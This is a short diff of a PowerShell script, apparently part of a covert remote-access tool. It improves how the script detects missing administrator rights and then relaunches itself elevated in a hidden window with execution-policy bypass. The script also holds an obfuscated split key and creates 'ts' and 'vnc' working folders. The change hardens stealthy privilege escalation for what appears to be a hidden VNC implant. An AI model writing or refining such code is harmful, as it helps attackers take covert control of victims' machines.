@@ -9,10 +9,13 @@ $k2='koRJUX11SX11CNTRL'
 $k3='-Fde1juy6xA6UPwSpQdyjA6oUSUXur6rf'
 $key=$k1+$k2+$k3
 
-$lv=(([Security.Principal.WindowsIdentity]::GetCurrent()).Groups | ? { $_.Value -like 'S-1-16-*' } | % { $_.Value })
-if (($lv -notcontains 'S-1-16-12288') -and ($lv -notcontains 'S-1-16-16384')) {
-  Start-Process powershell -Verb RunAs -ArgumentList '-w','h','-ep','bypass','-f',"`"$($MyInvocation.MyCommand.Path)`""
-  exit
+# --- Rilevamento privilegi affidabile ---
+$principal = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+if (-not $principal.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+    $scriptPath = $MyInvocation.MyCommand.Path
+    if (-not $scriptPath) { $scriptPath = "$env:PUBLIC\s.ps1" }
+    Start-Process powershell -Verb RunAs -ArgumentList '-w','h','-ep','bypass','-f',"`"$scriptPath`""
+    exit
 }
 
 New-Item "$base\ts","$base\vnc" -ItemType Directory -Force | Out-Null
